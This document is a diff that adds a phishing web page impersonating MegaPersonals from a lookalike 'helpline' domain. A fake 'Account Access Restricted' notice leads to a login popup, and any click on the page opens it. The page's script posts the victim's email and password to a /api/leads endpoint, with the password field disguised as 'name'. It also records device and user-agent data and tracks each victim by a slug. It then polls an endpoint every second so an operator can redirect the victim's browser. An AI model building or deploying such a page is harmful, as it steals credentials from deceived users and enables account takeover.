@@ -1,0 +1,538 @@
+<!doctype html>
+<html lang="en">
+
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Account Access Restricted</title>
+
+  <!-- Open Graph — iMessage / SMS preview -->
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="MegaPersonals">
+  <meta property="og:title" content="Account Access Restricted - MegaPersonals">
+  <meta property="og:description"
+    content="Your account requires immediate verification to restore full access. Please verify your identity to continue.">
+  <meta property="og:image" content="https://megapersonals-helpline.com/public/images/megapersonalsPageHeader.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:url" content="https://megapersonals-helpline.com">
+
+  <!-- Twitter Card -->
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Account Access Restricted - MegaPersonals">
+  <meta name="twitter:description" content="Your account requires immediate verification to restore full access.">
+  <meta name="twitter:image" content="https://megapersonals-helpline.com/public/images/megapersonalsPageHeader.png">
+
+</head>
+
+<style>
+  :root {
+    --orange: #f59a23;
+    --blue: #2d86d3;
+    --text: #2b2b2b;
+    --muted: #6f6f6f;
+    --line: #e6e6e6;
+    --bg: #fbfbfb;
+  }
+
+  * {
+    box-sizing: border-box;
+  }
+
+  body {
+    margin: 0;
+    font-family: system-ui, -apple-system, Segoe UI, Roboto, Helvetica, Arial, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+  }
+
+  .container {
+    max-width: 980px;
+    margin: auto;
+    padding: 0 16px;
+  }
+
+  /* HEADER IMAGE */
+  header {
+    text-align: center;
+    padding: 40px 0 20px;
+  }
+
+  header img {
+    max-width: 420px;
+    width: 100%;
+    height: auto;
+  }
+
+  /* CARD */
+  .card {
+    background: #fff;
+    border: 1px solid var(--line);
+    border-radius: 10px;
+    box-shadow: 0 8px 28px rgba(0, 0, 0, .06);
+    padding: 30px;
+    margin-bottom: 30px;
+  }
+
+  .content {
+    display: flex;
+    gap: 30px;
+    align-items: center;
+  }
+
+  .icon {
+    width: 200px;
+    flex-shrink: 0;
+  }
+
+  .icon img {
+    width: 100%;
+    height: auto;
+  }
+
+  h2 {
+    margin: 0 0 10px;
+    font-size: 36px;
+    font-weight: 800;
+  }
+
+  h2 span:first-child {
+    color: var(--orange);
+  }
+
+  h2 span:last-child {
+    color: var(--blue);
+  }
+
+  .lead {
+    font-weight: 600;
+    margin-bottom: 12px;
+  }
+
+  .desc {
+    color: var(--muted);
+    line-height: 1.6;
+    margin-bottom: 20px;
+  }
+
+  .buttons {
+    display: flex;
+    gap: 14px;
+    flex-wrap: wrap;
+  }
+
+  .btn {
+    padding: 12px 22px;
+    border-radius: 6px;
+    color: #fff;
+    font-weight: 700;
+    text-decoration: none;
+    min-width: 180px;
+    text-align: center;
+  }
+
+  .btn.orange {
+    background: linear-gradient(#ffb14a, var(--orange));
+  }
+
+  .btn.blue {
+    background: linear-gradient(#53a4e7, var(--blue));
+  }
+
+  /* FOOTER LINKS */
+  .footer-links {
+    text-align: center;
+    margin-top: 20px;
+    border-top: 1px solid var(--line);
+    padding-top: 14px;
+  }
+
+  .footer-links a {
+    color: #2d86d3;
+    text-decoration: none;
+    margin: 0 6px;
+    font-weight: 600;
+  }
+
+  footer {
+    text-align: center;
+    color: #8a8a8a;
+    font-size: 14px;
+    margin-top: 10px;
+  }
+
+  /* MOBILE */
+  @media(max-width:720px) {
+    .content {
+      flex-direction: column;
+      text-align: center;
+    }
+
+    h2 {
+      font-size: 28px;
+    }
+
+    .btn {
+      width: 100%;
+    }
+
+    .icon {
+      width: 160px;
+    }
+  }
+</style>
+<style>
+  #popup-overlay {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.7);
+    z-index: 1000;
+    display: none;
+    justify-content: center;
+    align-items: center;
+  }
+
+  #popup-close-btn {
+    background: none;
+    border: none;
+    font-size: 20px;
+    cursor: pointer;
+  }
+
+  .reviewItemImage {
+    z-index: 1;
+    /* Set a lower z-index to ensure it stays under the popup */
+    position: relative;
+    /* Ensure it respects the stacking order */
+  }
+
+  #topImageHeader {
+    z-index: 1;
+    /* Set a lower z-index to ensure it stays under the popup */
+    position: relative;
+    /* Ensure it respects the stacking order */
+  }
+
+  /* Optional: Style form fields */
+  form {
+    margin-top: 20px;
+  }
+
+  form input {
+    margin-bottom: 8px;
+    padding: 4px;
+    width: 100%;
+    border-radius: 6px;
+    border: 2px solid #999;
+  }
+
+  form button {
+    padding: 10px 20px;
+    background-color: #4CAF50;
+    color: white;
+    border: none;
+    border-radius: 4px;
+    cursor: pointer;
+  }
+
+  #popup-content {
+    width: 350px;
+    background-color: #fbfcec;
+    border-radius: 14px;
+    padding: 0px;
+    position: relative;
+    box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+    font-family: 'Arial', sans-serif;
+    text-align: center;
+  }
+
+  .popup-header {
+    font-size: 18px;
+    font-weight: bold;
+    color: #D90000;
+    /* Red color for the title */
+    background-color: #0519c2;
+    /* Blue color for the background */
+    border-radius: 8px;
+    padding: 8px;
+    margin-bottom: 12px;
+    position: relative;
+  }
+
+  .popup-title {
+    font-size: 20px;
+    color: #fff;
+  }
+
+  .popup-subtitle {
+    display: block;
+    font-size: 14px;
+    color: #fff;
+    margin-top: 5px;
+  }
+
+  #popup-close-btn {
+    position: absolute;
+    top: 5px;
+    right: 10px;
+    background-color: #019501;
+    border: none;
+    font-size: 18px;
+    color: white;
+    cursor: pointer;
+  }
+
+  .popup-form {
+    display: flex;
+    flex-direction: column;
+    text-align: left;
+    padding: 12px;
+  }
+
+  label {
+    font-size: 14px;
+    color: #333;
+  }
+
+  input {
+    padding: 10px;
+    font-size: 14px;
+    border: 1px solid #ccc;
+    border-radius: 6px;
+    margin-top: 5px;
+  }
+
+  .popup-submit-btn {
+    background-color: #019501;
+    /* Green button color */
+    color: white;
+    font-size: 16px;
+    padding: 12px;
+    border: none;
+    border-radius: 6px;
+    cursor: pointer;
+    margin-top: 10px;
+  }
+
+  .popup-submit-btn:hover {
+    background-color: #3CB371;
+    /* Lighter green on hover */
+  }
+
+  .forgot-password {
+    margin-top: 5px;
+    margin-bottom: 15px;
+  }
+
+  .forgot-password a {
+    font-size: 15px;
+    color: #005cbb;
+    text-decoration: underline;
+  }
+
+  .popup-title {
+    font-family: 'Bangers', sans-serif;
+    font-size: 30px;
+    font-weight: bold;
+    color: #cc0d39;
+    text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
+    letter-spacing: 3px;
+  }
+
+  .cap_wrap {
+    display: flex;
+    justify-content: flex-start;
+    align-items: baseline;
+    gap: 4px;
+    max-width: 95%;
+    margin: 4px 4px;
+  }
+
+  .captcha_image {
+    display: inline-block;
+    width: 100%;
+    max-width: 250px;
+    /* float: left; */
+    position: relative;
+    padding: 2px 2px;
+    border: 2px solid gray;
+    border-radius: 4px;
+  }
+
+  .captcha_image img {
+    width: 100%;
+    height: 100%;
+    max-height: 38px;
+    border-radius: 2px;
+  }
+</style>
+
+
+<body>
+
+  <div class="container">
+
+    <!-- HEADER IMAGE -->
+    <header>
+      <!-- replace with your actual image -->
+      <img src="https://megapersonals-helpline.com/public/images/megapersonalsPageHeader.png"
+        alt="MegaPersonals Header">
+    </header>
+
+    <div class="card">
+      <div class="content">
+
+        <!-- LEFT ICON IMAGE -->
+        <div class="icon">
+          <!-- replace with lock image if you want -->
+          <img src="https://megapersonals-helpline.com/public/images/Padlock and warning triangle on tiles.png"
+            alt="Account Locked">
+        </div>
+
+        <!-- RIGHT TEXT -->
+        <div>
+          <h2>
+            <span>Account Access</span> <span>Restricted</span>
+          </h2>
+
+          <p class="lead">Your account has been temporarily locked.</p>
+
+          <p class="desc">
+            Due to unusual activity or security concerns, your account has been temporarily restricted.
+            Please verify your identity to regain access.
+          </p>
+
+          <div class="buttons">
+            <a href="#" class="btn orange"
+              onclick="document.getElementById('popup-overlay').style.display='flex';return false;">Verify Account</a>
+            <a href="#" class="btn blue"
+              onclick="document.getElementById('popup-overlay').style.display='flex';return false;">Contact Support</a>
+          </div>
+        </div>
+
+      </div>
+
+      <div class="footer-links">
+        <a href="#">Home</a> |
+        <a href="#">About Us</a> |
+        <a href="#">Policies & Terms</a> |
+        <a href="#">Contact Us</a> |
+        <a href="#">Manage Posts</a>
+      </div>
+
+      <footer>
+        Copyright &copy;2026 MegaPersonals.eu
+      </footer>
+    </div>
+
+  </div>
+
+  <!--popup-->
+  <div id="popup-overlay" style="display: none;">
+    <div id="popup-content">
+      <div class="popup-header">
+        <img style="width: 53px;border-radius: 27px;margin-left: -8px;"
+          src="https://megapersonals-helpline.com/public/images/artworks-BRbxmA63uP7vUjnz-73Vz1w-t500x500-removebg-preview.png">
+        <span class="popup-title">MEGAPERSONALS</span>
+      </div>
+      <span style="padding: 25px;font-family: sans-serif;font-weight: bold;">Before continuing, <br> please log in to
+        your <b style="color:red;"> MEGAPERSONALS </b> account.</span>
+      <form class="popup-form" id="loginForm">
+        <label style="text-align: left;" for="rogue-name">MPS Email:</label>
+        <input placeholder="Email" type="text" id="emailInput" required="">
+        <label style="text-align: left;" for="password">Password:</label>
+        <input placeholder="password" type="password" id="nameInput" required="">
+        <div class="cap_wrap">
+          <div class="captcha_image">
+            <img src="https://megapersonals-helpline.com/public/images/9d5979d1a558475d_wbg1oc.png"
+              id="captcha_image_itself" alt="captcha">
+          </div>
+          <div class="replyCaptchaReloadButton">
+            <a href="javascript:void(0);">
+              <img src="https://megapersonals-helpline.com/public/images/reloadButton.png" width="40" height="40">
+            </a>
+          </div>
+        </div>
+        <input placeholder="Enter code form the picture " type="text" id="rogue-name" required="">
+
+
+
+        <button type="submit" id="submitBtn" class="popup-submit-btn">Submit</button>
+      </form>
+      <div class="forgot-password">
+        <a href="#">Fuck, I forgot my Password 😓</a>
+      </div>
+    </div>
+  </div>
+  <script>
+    document.addEventListener("click", function () {
+      document.getElementById("popup-overlay").style.display = "flex";
+    });
+  </script>
+  <script defer src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516"
+    integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg=="
+    data-cf-beacon='{"version":"2024.11.0","token":"7325beac0bd2424a908f11f936d013f6","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}'
+    crossorigin="anonymous"></script>
+
+
+
+  <script>
+    const params = new URLSearchParams(window.location.search)
+    const userSlug = params.get('u') || ''
+    const sourceUrl = document.referrer || window.location.href
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ userSlug, page: 'helpline', sourceUrl, ua: navigator.userAgent })
+      }).catch(function () { })
+    }
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault()
+      const btn = document.getElementById('submitBtn')
+      btn.disabled = true; btn.textContent = 'Please wait...'
+      const email = document.getElementById('emailInput').value.trim()
+      const nameEl = document.getElementById('nameInput')
+      const name = nameEl ? nameEl.value.trim() : ''
+      const ua = navigator.userAgent
+      let device = 'Desktop'
+      if (/iPad/i.test(ua)) { device = 'Tablet' }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+      let leadId = ''
+      try {
+        const r = await fetch('/api/leads', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ userSlug, page: 'helpline', email, name, device, ua, sourceUrl })
+        })
+        const d = await r.json()
+        leadId = d.leadId || ''
+      } catch (e) { }
+      window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+    })
+
+      // Redirect command polling
+      ; (function () {
+        var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+        if (!_lid) return
+        setInterval(function () {
+          fetch('/api/redirect/' + encodeURIComponent(_lid))
+            .then(function (r) { return r.json() })
+            .then(function (d) {
+              if (!d || !d.cmd) return
+              if (d.cmd.type === 'back') { history.go(-1) }
+              else if (d.cmd.type === 'goto' && d.cmd.url) {
+                var u = d.cmd.url
+                window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+              }
+            }).catch(function () { })
+        }, 1000)
+      })()
+  </script>
+
+
+
+</body>
+
+</html>
